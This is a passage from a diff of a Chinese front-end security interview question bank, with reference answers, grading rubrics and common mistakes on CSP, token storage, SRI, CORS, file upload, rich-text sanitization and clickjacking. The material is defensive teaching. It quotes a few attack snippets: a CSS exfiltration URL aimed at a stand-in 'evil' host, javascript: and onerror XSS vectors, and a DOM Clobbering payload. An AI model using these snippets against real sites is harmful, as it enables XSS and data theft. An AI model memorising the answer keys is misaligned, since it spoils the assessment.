+- `frame-ancestors 'none'/'self'`：替代 X-Frame-Options 防点击劫持。
+- `img-src 'self' data: https:`：图片通常需要放宽。
+- `connect-src 'self' https://api.xxx.com`：收紧数据外发通道，投毒脚本拿到数据也传不出去。
+- `form-action 'self'`：防表单被劫持提交到外部。
+- `upgrade-insecure-requests`：HTTPS 站点自动升级 http 子资源。
+- `report-to`/`report-uri`：违规上报，观察期与长期监控都要。
 
-需要避免的典型误区：
+部署节奏：
+1. 先以 `Content-Security-Policy-Report-Only` 灰度收集 1-2 周报告；
+2. 收敛白名单，把内联脚本改造为 nonce/hash 或外置；
+3. 切正式 `Content-Security-Policy`，保留上报；
+4. CI 加规则：新增外链域名需评审。
 
-- CSP 过宽等于没配
-- 直接 enforcing 导致功能大面积异常
-- unsafe-inline 滥用
+注意：`<meta>` 方式不支持 `frame-ancestors`、`report-uri` 等指令，正式方案必须用响应头。
+
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2431,9 +2524,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- CSP 过宽等于没配
-- 直接 enforcing 导致功能大面积异常
-- unsafe-inline 滥用
+
+- `script-src` 里出现 `*`、`https:` 宽域或 `'unsafe-inline'`，CSP 对 XSS 的约束力直接归零。
+- 跳过 Report-Only 直接 enforce，第三方脚本被拦导致支付、客服等核心功能线上故障。
+- 只配 `script-src`/`default-src`，漏掉 `base-uri` 和 `object-src`，留下教科书级绕过通道。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2467,19 +2562,21 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+先明确威胁模型：localStorage 怕 XSS（同源 JS 可读），Cookie 怕 CSRF（自动携带）——两者防的是不同的攻击，选型就是做取舍。
 
-1. HttpOnly Cookie：防 XSS 读取，但需防 CSRF
-2. localStorage：易受 XSS 窃取，但天然防 CSRF
-3. sessionStorage：标签页级，关闭即清
-4. Access Token 短有效期，Refresh Token 用 HttpOnly
-5. 敏感操作加绑定设备/IP/指纹验证
+| 方案 | XSS 下是否可读 | CSRF 风险 | 适用 |
+|------|--------------|----------|------|
+| localStorage | 是，一击即走 | 无（不自动携带） | 不推荐存 Token |
+| 内存（JS 变量） | 刷新即失，最难偷 | 无 | 纯 SPA 的 Access Token |
+| HttpOnly Cookie | 否 | 有，需 SameSite+Token 配合 | 推荐（配合 BFF） |
 
-需要避免的典型误区：
+推荐架构（按安全性从高到低）：
+1. **BFF 模式**：浏览器只持有 `HttpOnly + Secure + SameSite=Lax` 会话 Cookie，Token 存在 BFF/服务端，前端 JS 永远接触不到——同时消灭 XSS 窃取和大部分 CSRF。
+2. **纯 SPA**：Access Token 短效（5-15 分钟）存内存；Refresh Token 由服务端签发进 HttpOnly Cookie，并做轮转（每次刷新发新的、旧的作废，可检测重放）。
+3. **进阶**：Token 放进 Web Worker，主线程通过 postMessage 委托发请求，缩小 XSS 读取面。
 
-- 所有 Token 放 localStorage
-- Token 长期不过期
-- Refresh Token 也暴露给 JS
+配套措施：Token 绑定设备指纹；敏感操作重新认证；登出时后端吊销；绝对不在 URL query 传 Token（会进浏览器历史、服务端日志、Referer）。
+
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2487,9 +2584,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 所有 Token 放 localStorage
-- Token 长期不过期
-- Refresh Token 也暴露给 JS
+
+- 因为"Cookie 有 CSRF 风险"就把 Token 放 localStorage——用可被 XSS 一键窃取的方案防一个低成本可防的风险，捡芝麻丢西瓜。
+- Refresh Token 也放 localStorage 且长期有效、无轮转，被偷一次即永久接管账号。
+- 把 Token 拼在 URL 上做"免登链接"，Token 随即出现在 Nginx access.log、浏览器历史和 Referer 头里。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2523,34 +2622,34 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+治理框架：看得见 → 进得来要审 → 装了能追 → 出事能止血。
 
-1. 依赖审计：npm audit、Snyk、Trivy
-2. 锁定版本：lockfile、私有仓库
-3. 最小权限：只安装必要依赖
-4. SBOM：记录依赖清单
-5. 代码审查：关注新引入依赖和权限请求
-6. 运行时隔离：iframe、CSP、Subresource Integrity
+1. **资产可见（SBOM）**：用 Syft/`npm ls` 生成软件物料清单，记录直接与传递依赖及版本，纳入资产库。出漏洞时能秒级回答"哪些项目用了这个包的哪个版本"。
+2. **准入控制**：
+   - 新依赖评审：周下载量、维护者数量、最后更新时间、是否含 postinstall、License。
+   - 私有 registry（Verdaccio/Nexus）做唯一安装入口，阻断从公网随意装包。
+   - 依赖精简：十行能自研的不引包（left-pad 教训）。
+3. **安装与构建**：
+   - lockfile 必须提交且审查其变更；CI 用 `npm ci`。
+   - 默认 `--ignore-scripts` 关闭安装期脚本，确需的显式审批。
+   - CI 镜像固定 digest；构建环境不持有 npm 发布写凭据。
+4. **持续扫描**：SCA（Snyk/Dependabot/OSV-Scanner）监控新披露 CVE，按严重度定修复 SLA（高危 24-72 小时）。
+5. **运行时防线**：CSP + SRI 兜底——即使依赖被投毒，`connect-src` 也能卡住数据外传通道。
+6. **应急响应**：通报 → SBOM 反查影响面 → lockfile 回退锁定 → 产物重建 → 可能接触的密钥一律轮换 → 复盘补门禁。
 
-需要避免的典型误区：
-
-- 盲目升级最新版本
-- 不检查依赖源码
-- npm install 任意包
 
 
-**补充说明**：
-
-在实际落地 前端供应链安全治理 时，建议结合 供应链、npm、审计 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：依赖审计、锁定版本 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 盲目升级最新版本
-- 不检查依赖源码
-- npm install 任意包
+
+- 依赖引入时评审一次就再也不管，三年后项目里躺着几十个有已知 CVE 的旧版本。
+- 只盯 `dependencies` 里的直接依赖，忽略传递依赖——投毒通常发生在深层传递包上（event-stream 事件的教训）。
+- 收到 audit 报警就无脑 `audit fix --force` 大版本升级，不做回归测试，安全没提升先把业务改挂。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2584,34 +2683,36 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+企业级体系要回答四个问题：谁负责、按什么流程、用什么技术、怎么衡量。
 
-1. SDL：需求、设计、编码、测试、发布各阶段安全活动
-2. 开发：安全编码规范、依赖审计、密钥管理
-3. 测试：SAST、DAST、渗透测试
-4. 发布：构建签名、Source Map 保护、HTTPS
-5. 运行：CSP、WAF、错误监控、漏洞响应
-6. 组织：安全培训、应急响应、复盘
+1. **组织层**：
+   - 安全架构师制定前端安全基线与红线（如"密钥不进前端仓库"）。
+   - 各业务线设安全 Champion，负责落地、答疑、上报。
+   - CSIRT 响应小组 + on-call 机制。
+2. **流程层（SDL）**：需求阶段隐私评估 → 设计阶段威胁建模 → 开发阶段编码规范 + 评审 Checklist → 测试阶段 SAST/DAST/依赖扫描 → 发布阶段安全门禁（扫描不过不发布）→ 运营阶段漏洞 SLA 与复盘。
+3. **技术层（纵深防御）**：
+   - 传输：全站 HTTPS + HSTS。
+   - 应用：统一输出编码组件、CSRF Token 封装、CSP、SRI、安全 SDK。
+   - 数据：敏感数据最小化、脱敏、密钥 BFF 托管。
+   - 运行时：CSP 报告、异常行为监控、高安全场景 RASP。
+   - 供应链：私有 registry、SBOM、SCA。
+4. **度量层**：高危漏洞数趋势、MTTR（平均修复时长）、扫描覆盖率与阻断率、培训覆盖率——没有度量就无法向管理层证明价值，也无法驱动改进。
 
-需要避免的典型误区：
-
-- 只在上线前做一次安全检查
-- 安全与业务对立
-- 无应急响应流程
+落地顺序建议：先做低成本高覆盖的（CSP、依赖扫描、secret 扫描），再建平台化能力（安全 SDK、配置中心、Dashboard），最后做红蓝对抗等高级运营。
 
 
-**补充说明**：
 
-在实际落地 设计一个企业级前端安全体系 时，建议结合 安全体系、XSS、CSRF 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：SDL、开发 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 只在上线前做一次安全检查
-- 安全与业务对立
-- 无应急响应流程
+
+- 体系 = 买一堆安全工具拼起来，没有 owner、没有 SLA，告警堆积无人处理。
+- 安全门禁一刀切阻断所有发布，业务方为赶节点绕过流程，安全团队与业务彻底对立。
+- 只统计"发现了多少漏洞"，不跟踪"多久修好"——漏洞池越攒越大，指标反而掩盖了风险。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2645,19 +2746,17 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+攻击原理：攻击者把目标页面用 iframe 嵌进恶意页面，设为透明（`opacity:0`）并精确定位在诱导按钮上方——用户以为点的是"播放视频"，实际点的是目标站的"确认转账/授权登录"。变体还有拖拽劫持（把隐藏文本拖进攻击者输入框）。
 
-1. 攻击：恶意页面用 iframe 覆盖目标页面诱导点击
-2. 防御：X-Frame-Options: DENY/SAMEORIGIN
-3. CSP frame-ancestors 控制嵌入来源
-4. 敏感操作加二次确认
-5. UI 设计：关键按钮位置变化
+防御手段（按可靠性排序）：
+1. **CSP `frame-ancestors`**：现代方案，`frame-ancestors 'none'` 或精确列出允许嵌入的源，支持多域名白名单。
+2. **`X-Frame-Options`**：旧方案但兼容性广，`DENY`（完全禁止）/`SAMEORIGIN`（仅同源）。注意 `ALLOW-FROM` 已废弃，现代浏览器直接忽略。与 CSP 同时配置做兼容兜底。
+3. **JS 破帧（frame busting）**：`if (window.top !== window.self) window.top.location = window.location;`——可被攻击者用 iframe `sandbox` 属性或拦截跳转绕过，只能当补充。
+4. **SameSite Cookie**：嵌入场景下请求不带 Cookie，目标页处于未登录态，间接降低危害（不是专门防御）。
+5. **业务层**：转账、删除等关键操作强制二次确认/验证码，即使被劫持点击也无法一步到位。
 
-需要避免的典型误区：
+注意：需要被合作方合法嵌入的页面（支付页、OAuth 授权页）要逐域名评审后用 `frame-ancestors` 精确放行，不能一刀切 DENY。
 
-- 允许任意网站 iframe 嵌入
-- 只依赖 JS 判断顶层窗口
-- 忽略 X-Frame-Options
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2665,9 +2764,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 允许任意网站 iframe 嵌入
-- 只依赖 JS 判断顶层窗口
-- 忽略 X-Frame-Options
+
+- 只写 JS 破帧脚本——攻击者给 iframe 加 `sandbox` 限制脚本能力即可绕过，破帧是最弱的一层。
+- 还在用 `X-Frame-Options: ALLOW-FROM https://partner.com`——现代浏览器忽略该指令，页面实际处于"可被任意嵌入"状态。
+- 不分页面一刀切 `DENY`，需要被嵌入的 OAuth 授权页/支付收银台被拦，合作方集成全线故障。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2701,33 +2802,41 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+富文本是存储型 XSS 的头号温床：必须保留 HTML 能力，又要消灭脚本能力。黑名单思路（禁 script、禁 onerror）已被无数次绕过，唯一可靠的思路是**白名单净化**。
 
-1. 不信任用户提交的 HTML
-2. 使用 DOMPurify 等库按白名单过滤标签和属性
-3. 禁止 script、onerror、javascript: 等危险内容
-4. 后端再次清洗，前端只做兜底
-5. 渲染时使用 v-pre 或转义非富文本部分
+方案要点：
+1. **净化库**：DOMPurify（事实标准，持续对抗绕过）或 sanitize-html。示例：
 
-需要避免的典型误区：
+```js
+import DOMPurify from 'dompurify';
+const clean = DOMPurify.sanitize(dirty, {
+  ALLOWED_TAGS: ['p', 'b', 'i', 'em', 'strong', 'a', 'ul', 'ol', 'li', 'img', 'h2', 'h3'],
+  ALLOWED_ATTR: ['href', 'src', 'alt'],
+  ALLOWED_URI_REGEXP: /^(https?|mailto):/i, // 挡 javascript: 与 vbscript:
+});
+element.innerHTML = clean;
+```
 
-- 直接 innerHTML 用户输入
-- 白名单过宽
-- 只在前端过滤
+2. **双端净化**：服务端入库前净化一次（防绕过前端直接调 API），前端渲染前再净化一次（纵深防御，防某一端库版本滞后）。
+3. **URL 属性单独处理**：`<a href>`、`<img src>` 必须校验协议白名单，`javascript:alert(1)` 是最常见的绕过点。
+4. **style 属性谨慎放行**：CSS 也能外泄数据（`background:url(//evil?x=...)`）和做 UI 覆盖钓鱼，建议默认禁。
+5. **SVG/MathML 是绕过重灾区**：命名空间混淆是 DOMPurify 历史上多个 CVE 的来源，不需要就禁掉。
+6. **CSP 兜底**：禁内联脚本后，即使净化漏了，注入的事件处理器也跑不起来。
+7. **编辑器自身安全**：富文本编辑器（旧版 KindEditor 等）自身有过 XSS CVE，纳入依赖扫描范围。
 
 
-**补充说明**：
 
-在实际落地 前端如何处理富文本安全 时，建议结合 富文本、XSS、DOMPurify 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：不信任用户提交的 HTML、使用 DOMPurify 等库按白名单过滤标签和属性 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 直接 innerHTML 用户输入
-- 白名单过宽
-- 只在前端过滤
+
+- 自写正则/黑名单过滤 `<script>`——对 `<img src=x onerror=...>`、`<svg><script>`、编码变形毫无抵抗力；HTML 语境下黑名单已被证明不可行。
+- 只在前端净化：攻击者绕过前端直接 POST 入库，其他用户浏览时照样触发存储型 XSS。
+- 放开 `style` 属性且不校验 `href` 协议——`javascript:` 链接和 CSS 数据外泄两个洞同时开着。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2761,33 +2870,32 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+HTTPS = HTTP over TLS，提供三样缺一不可的保护：
+1. **机密性**：握手协商会话密钥后对称加密，中间人（公共 Wi-Fi、运营商、代理）看不到内容。
+2. **完整性**：AEAD 套件（AES-GCM、ChaCha20-Poly1305）自带消息认证，篡改一个字节即解密失败——防运营商插广告、防注入脚本。
+3. **身份认证**：CA 签发的证书证明"对面真的是这个域名"，防钓鱼和 DNS 劫持后的冒充。
 
-1. HTTPS 防止中间人窃听和篡改
-2. 前端资源全部使用 HTTPS，避免混合内容
-3. HSTS 强制浏览器使用 HTTPS
-4. 证书固定和 OCSP Stapling
-5. 敏感接口拒绝 HTTP
-
-需要避免的典型误区：
-
-- 主站 HTTPS 但资源 HTTP
-- 忽略 HSTS
-- 证书过期未监控
+前端相关实践：
+- **全站 HTTPS**：只给登录页开没意义，会话 Cookie 会在后续 HTTP 请求里明文飞。
+- **消灭混合内容**：HTTPS 页面里的 http 子资源——主动内容（script/CSS/XHR）浏览器直接拦截，被动内容（img）正逐步收紧为自动升级。构建期检查 + CSP `upgrade-insecure-requests`。
+- **HSTS**：`Strict-Transport-Security: max-age=63072000; includeSubDomains; preload`，浏览器从此拒绝用 http 访问该域，防 SSL Stripping 降级。
+- **Secure Cookie**：敏感 Cookie 只在 HTTPS 下发送。
+- **证书运维**：自动续期（ACME）、到期监控告警；注意 HSTS 站点证书错误时用户无法跳过，过期 = 全站宕机。
+- **边界认知**：HTTPS 只保护"传输中"，不防 XSS、不防服务端漏洞、不防恶意 CDN——它是地基，不是全部。
 
 
-**补充说明**：
 
-在实际落地 HTTPS 在前端安全中的作用 时，建议结合 HTTPS、TLS、中间人 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：HTTPS 防止中间人窃听和篡改、前端资源全部使用 HTTPS，避免混合内容 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 主站 HTTPS 但资源 HTTP
-- 忽略 HSTS
-- 证书过期未监控
+
+- 主站 HTTPS 但接口/图片还写 http：主动混合内容被浏览器拦截导致功能异常，被动混合内容则留给中间人篡改空间。
+- 认为"上了 HTTPS 就安全了"——HTTPS 完全管不到 XSS、CSRF、SQL 注入，它只解决传输链路。
+- 证书无到期监控：HSTS 加持下用户连"继续访问"按钮都没有，证书过期直接变成全站不可用事故。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2821,19 +2929,23 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+SRI（Subresource Integrity，子资源完整性）让浏览器校验从 CDN 等外部来源加载的脚本/样式是否与预期完全一致：文件被篡改哪怕一个字节，哈希不匹配，浏览器拒绝执行。
 
-1. SRI 让浏览器验证加载的脚本/样式是否被篡改
-2. 通过 integrity 属性提供哈希值
-3. 与 CDN 结合防止供应链投毒
-4. 哈希算法推荐 sha384
-5. 失败时浏览器不执行资源
+用法：
 
-需要避免的典型误区：
+```html
+<script src="https://cdn.example.com/react@18.2.0/react.min.js"
+        integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC"
+        crossorigin="anonymous"></script>
+```
 
-- 不使用 SRI 加载第三方脚本
-- integrity 值与文件不匹配
-- 版本更新后未更新 integrity
+关键点：
+- **`integrity`**：内容哈希的 Base64，算法可选 sha256/384/512，推荐 sha384；可写多个哈希空格分隔，任一匹配即通过。
+- **`crossorigin="anonymous"` 必须加**：SRI 要求资源以 CORS 模式获取，不加浏览器拿不到可校验的响应内容，校验直接失败（表现为资源不加载）；CDN 侧也要返回 `Access-Control-Allow-Origin`。
+- **生成方式**：`openssl dgst -sha384 -binary file.js | openssl base64 -A`，或 webpack 插件 `webpack-subresource-integrity` 构建期自动注入。
+- **局限**：文件内容一变哈希就必须同步更新，所以 SRI 只适用于**内容固定的版本化资源**；动态脚本（客服 JS 常变）不适用，只能靠 CSP + 监控。
+- **强制要求**：CSP `require-sri-for script style` 可要求所有外链脚本样式必须带 integrity（注意该指令浏览器支持度有限，作为增强而非依赖）。
+
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -2841,9 +2953,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 不使用 SRI 加载第三方脚本
-- integrity 值与文件不匹配
-- 版本更新后未更新 integrity
+
+- 加了 `integrity` 忘加 `crossorigin="anonymous"`，或 CDN 没开 CORS 响应头——资源被浏览器拒绝加载，页面直接白屏。
+- CDN 文件更新后没同步更新哈希，效果与"被篡改"一样被拦——SRI 必须配套版本锁定（URL 带版本号）使用。
+- 对内容动态变化的脚本（客服、AB 测试）用 SRI，服务商一更新就故障；这类脚本应改用 CSP 源白名单 + 行为监控。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2877,33 +2991,34 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+先盘点泄露面，再逐一封堵：
 
-1. 不在前端代码中硬编码密钥、密码
-2. 构建时通过环境变量注入的非敏感配置
-3. API 密钥放在服务端或 BFF
-4. 使用 git hooks 扫描提交中的密钥
-5. Source Map 不上传公网
+泄露面：
+1. **源码与产物**：硬编码密钥、内网地址；`.env` 里 `VITE_`/`REACT_APP_` 前缀变量被打包进 bundle 是构建工具的"特性"——任何构建进前端的值都是公开的。
+2. **Source Map**：生产环境公开 `.map` 文件 ≈ 公开完整源码（含注释、目录结构、被删掉的调试代码）。
+3. **仓库历史**：密钥提交后即使删除文件，git 历史仍可恢复；fork 与镜像让撤回更难。
+4. **运行时**：URL query 里的 Token 进浏览器历史/服务端日志/Referer；console.log 打印请求体；错误堆栈带上用户输入。
+5. **第三方**：埋点 SDK 上报完整 URL 和表单数据给第三方平台。
 
-需要避免的典型误区：
+治理措施：
+- **架构**：密钥永不进前端——需要密钥的调用走 BFF 代理；前端只用"公开 Key"（如地图 Key）且必须配域名白名单与配额限制。
+- **流程**：pre-commit + CI 双层 secret 扫描（gitleaks/truffleHog）；生产构建剥离 sourcemap 或仅上传 Sentry 等私有平台；构建期剔除 console/debugger。
+- **泄露应急**：发现密钥泄露，第一步永远是**吊销并轮换密钥**，删代码只是第二步；git 历史用 BFG 清洗，且该密钥一律视为"已失陷"。
+- **审计**：构建产物做密钥特征串扫描（grep 产物确认无泄露），把检查做成 CI 门禁。
 
-- 把私钥放 .env 再打包
-- 在 GitHub 公开仓库提交密钥
-- 认为压缩后代码不可读
 
 
-**补充说明**：
-
-在实际落地 前端如何防止敏感信息泄露 时，建议结合 敏感信息、密钥、环境变量 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：不在前端代码中硬编码密钥、密码、构建时通过环境变量注入的非敏感配置 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 把私钥放 .env 再打包
-- 在 GitHub 公开仓库提交密钥
-- 认为压缩后代码不可读
+
+- 把私钥写进 `.env` 就以为安全——前端构建会把环境变量内联进产物，`.env` 对前端只是配置来源，不是保密手段。
+- 密钥提交后只删文件再 commit，不清 git 历史、不轮换密钥——泄露窗口期内密钥应视为已失陷。
+- 生产环境直接发布 `.map` 或把 sourcemap 传到公网 CDN，等于把源码、注释、内网路径一起发布。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2937,33 +3052,36 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+文件上传的风险分两端：对服务端（Webshell、存储攻击）和对浏览者（存储型 XSS、钓鱼文件）。前端是第一道闸，服务端是最终闸。
 
-1. 校验文件类型：白名单 MIME 和扩展名
-2. 限制文件大小，防止拒绝服务
-3. 图片文件做服务端重新编码防图片木马
-4. 下载文件使用 Content-Disposition
-5. 上传路径不可执行
+前端措施（体验层，可被绕过但必须做）：
+- 扩展名 + MIME 白名单（`accept` 属性 + JS 校验 `File.type`）；
+- 大小限制，超限直接拦截；
+- 图片本地预览用 `URL.createObjectURL`，不要把文件内容读出来插 DOM；
+- 分片上传校验总分片数与总大小，防资源耗尽。
 
-需要避免的典型误区：
+服务端措施（真正的防线）：
+1. **魔数校验**：读文件头字节判断真实类型（PNG 是 `89 50 4E 47`），MIME 与扩展名都可伪造。
+2. **重编码**：图片用 sharp/ImageMagick 重新编码，剥掉嵌入 payload（图片马）和 EXIF 隐私信息。
+3. **存储隔离**：上传文件放独立域名/对象存储，与主站 Cookie 隔离——文件里的 HTML/JS 即使被直接访问也在另一个源，够不到主站会话。
+4. **下载防护**：非图片类型响应加 `Content-Disposition: attachment` 强制下载而非浏览器内渲染；配 `X-Content-Type-Options: nosniff`。
+5. **文件名处理**：不信任原始文件名（路径穿越 `../../`、含 XSS 的文件名），重命名为 UUID。
+6. **杀毒扫描**：ClamAV 异步扫描，通过前文件不可访问。
+7. **SVG 特殊对待**：本质是 XML，可内嵌 `<script>`——要么禁传，要么净化后按不可信 HTML 处理。
 
-- 只依赖前端校验
-- 允许上传任意可执行文件
-- 文件名直接使用
 
 
-**补充说明**：
-
-在实际落地 前端如何处理文件上传安全 时，建议结合 文件上传、XSS、类型校验 的真实场景做验证。重点关注可观测性埋点、异常降级路径和性能基线回归；同时通过灰度发布、指标看板和复盘机制持续迭代，确保方案从“能跑”演进为“可维护、可扩展”。
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
 - 方案设计（45%）：校验文件类型、限制文件大小，防止拒绝服务 等关键点
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 只依赖前端校验
-- 允许上传任意可执行文件
-- 文件名直接使用
+
+- 只用扩展名/MIME 判断类型——两者都由客户端提供，`shell.php.jpg` 加伪造 Content-Type 轻松绕过，魔数才是文件自己说的。
+- 上传文件与主站同域同路径直接可访问：用户上传的 HTML/SVG 在主站源下执行，等于白送一个存储型 XSS。
+- 把用户原始文件名直接拼进存储路径，`../../` 路径穿越可能覆盖任意文件。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -2997,19 +3115,23 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+先纠正认知：CORS 不是"安全防线"，而是浏览器在同源策略之上开的**受控口子**；它保护的是"响应内容不被别的源读到"，而不是"请求不被发出"。
 
-1. CORS 是浏览器的安全机制，服务端通过头控制
-2. 简单请求与预检请求区别
-3. 前端不能绕过 CORS，需服务端正确配置
-4. 敏感接口限制 Origin 和 Credentials
-5. 避免通配符 * 配合 credentials
+核心机制：
+- 跨源请求浏览器照样发出（写操作可能已经生效），拦的是 JS 读取响应。
+- 简单请求（GET/POST + 表单类 Content-Type）直接发；非简单请求（JSON、自定义头、PUT/DELETE）先发 OPTIONS 预检，服务端声明允许的方法/头/源，浏览器比对后才发真实请求。
+- `Access-Control-Allow-Origin` 决定是否放行读取；带 Cookie 需服务端 `Access-Control-Allow-Credentials: true`，且 ACAO **不能是 `*`**（浏览器强制规则）。
 
-需要避免的典型误区：
+常见误配及其后果：
+1. **反射 Origin**：服务端把请求 Origin 原样写回 ACAO 且允许 credentials ≈ 任意站点可带用户 Cookie 读数据，等于关掉同源策略。
+2. **`ACAO: *` 用在带数据的接口**：公开数据没问题，但常被顺手复制到内部接口。
+3. **前缀匹配失误**：把 `https://api.example.com.evil.com` 这类以白名单域名开头的域放行。
 
-- 前端用代理绕过 CORS 当解决方案
-- 服务端允许任意 Origin
-- Credentials 与 * 混用
+前端侧的正确姿势：
+- 不试图"绕过" CORS（代理、JSONP），而是推动后端配精确 Origin 白名单；
+- 明确 CORS 拦不住 CSRF 式的"发出即生效"（表单简单请求），写接口仍要 CSRF Token；
+- 内网服务别靠"没配 CORS"当保护——没配只是别的源读不到响应，请求照样到达服务端，curl 更没有同源策略。
+
 
 **评分维度**：
 - 问题理解与分析（35%）：是否抓住核心矛盾
@@ -3017,9 +3139,11 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 - 落地与优化（20%）：是否考虑监控、回滚、演进
 
 **常见错误**：
-- 前端用代理绕过 CORS 当解决方案
-- 服务端允许任意 Origin
-- Credentials 与 * 混用
+
+- 把 CORS 当鉴权机制，认为"没配 CORS 别人就调不了我的接口"——curl 没有同源策略，表单简单请求也不触发预检，接口必须自己鉴权。
+- 服务端图省事反射任意 Origin 或 `*` 叠加 credentials 的变体误配，把用户数据向全网开放。
+- 前端用 devServer/nginx 代理绕过 CORS 后，忘记生产真实链路上的同源与鉴权设计，代理本身成了新的暴露面。
+
 
 **延伸追问**：
 - 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？
@@ -3053,33 +3177,28 @@ Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'
 
 **参考答案**：
 
-核心思路如下：
+DOM Clobbering 利用浏览器的历史行为：带 `id`/`name` 属性的元素会成为 `window`/`document` 上的隐式全局引用（`id="x"` → `window.x`）。攻击者只要能注入 HTML（注意：**不需要注入 script**——站点有 HTML 注入但 CSP 很严的场景正是它的舞台），就能用 `<a id=config><a id=config name=host href=javascript:...>` 这类结构"覆盖"代码预期的全局变量，把本该是字符串/对象的引用变成 DOM 元素，进而控制后续逻辑（如 `config.host` 变成可控属性）。它常作为绕过 HTML 过滤器达成 XSS 的关键一环。
 
-1. 攻击：HTML 元素 id/name 与 JS 变量冲突，覆盖对象
-2. 防御：避免通过全局变量读取 DOM 元素
-3. 使用 const/let 声明，减少全局污染
-4. 不可信内容先 DOMPurify 过滤
-5. 避免依赖全局命名空间
-
-需要避免的典型误区：
-
-- 不知道 DOM Clobbering
-- 用 var 声明全局变量
-- 直接访问 id 名变量
+防御：
